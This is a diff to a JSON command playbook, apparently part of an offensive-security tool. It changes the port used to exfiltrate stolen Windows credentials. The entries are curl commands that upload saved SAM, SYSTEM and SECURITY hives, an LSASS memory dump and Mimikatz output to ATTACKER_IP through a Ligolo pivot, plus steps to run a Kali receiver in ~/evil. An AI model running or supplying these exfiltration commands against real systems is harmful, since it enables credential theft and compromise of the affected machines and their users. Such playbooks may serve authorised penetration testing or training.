@@ -21833,7 +21833,7 @@
    },
    {
     "cmd": "cd ~/evil && python3 ~/atlas-wt/v10-integration/scripts/atlas-upload-server.py",
-    "explanation": "Kali: stop the old python3 -m http.server on 8081, then run this from ~/evil. It serves downloads and receives uploads on the same port; keep the Ligolo 8081 listener.",
+    "explanation": "Kali: keep your existing 8081 download server running. In a second terminal, run this receiver from ~/evil for files sent back over Ligolo port 8082.",
     "section": "DUMP",
     "route": "A shell on the box",
     "method": "avsafe",
@@ -21841,7 +21841,7 @@
     "pivotOnly": true
    },
    {
-    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:sam -T %TEMP%\\sam http://ATTACKER_IP:8081/ && curl.exe -f -H X-Atlas-Name:sys -T %TEMP%\\sys http://ATTACKER_IP:8081/ && curl.exe -f -H X-Atlas-Name:sec -T %TEMP%\\sec http://ATTACKER_IP:8081/\"",
+    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:sam -T %TEMP%\\sam http://ATTACKER_IP:8082/ && curl.exe -f -H X-Atlas-Name:sys -T %TEMP%\\sys http://ATTACKER_IP:8082/ && curl.exe -f -H X-Atlas-Name:sec -T %TEMP%\\sec http://ATTACKER_IP:8082/\"",
     "explanation": "On the box: send each saved hive to the pivot IP over Ligolo. The Kali receiver writes sam, sys and sec in ~/evil. A failed upload stops the chain.",
     "section": "DUMP",
     "route": "A shell on the box",
@@ -21912,7 +21912,7 @@
     "directOnly": true
    },
    {
-    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:lsass.dmp -T %TEMP%\\lsass.dmp http://ATTACKER_IP:8081/\"",
+    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:lsass.dmp -T %TEMP%\\lsass.dmp http://ATTACKER_IP:8082/\"",
     "explanation": "On the box: send the LSASS dump to the same Kali receiver over the pivot. Only run this if the dump was created.",
     "section": "DUMP",
     "route": "A shell on the box",
@@ -21942,12 +21942,11 @@
     "section": "DUMP",
     "route": "A shell on the box",
     "method": "mimikatz",
-    "env": "kali",
-    "directOnly": true
+    "env": "kali"
    },
    {
     "cmd": "cd ~/evil && python3 ~/atlas-wt/v10-integration/scripts/atlas-upload-server.py",
-    "explanation": "Kali: stop the old python3 -m http.server on 8081, then run this from ~/evil. It serves downloads and receives uploads on the same port; keep the Ligolo 8081 listener.",
+    "explanation": "Kali: keep your existing 8081 download server running. In a second terminal, run this receiver from ~/evil for files sent back over Ligolo port 8082.",
     "section": "DUMP",
     "route": "A shell on the box",
     "method": "mimikatz",
@@ -22018,7 +22017,7 @@
     "directOnly": true
    },
    {
-    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:mk.txt -T %TEMP%\\mk.txt http://ATTACKER_IP:8081/\"",
+    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:mk.txt -T %TEMP%\\mk.txt http://ATTACKER_IP:8082/\"",
     "explanation": "On the box: send mk.txt to Kali through the pivot. Run only if Mimikatz produced mk.txt.",
     "section": "DUMP",
     "route": "A shell on the box",
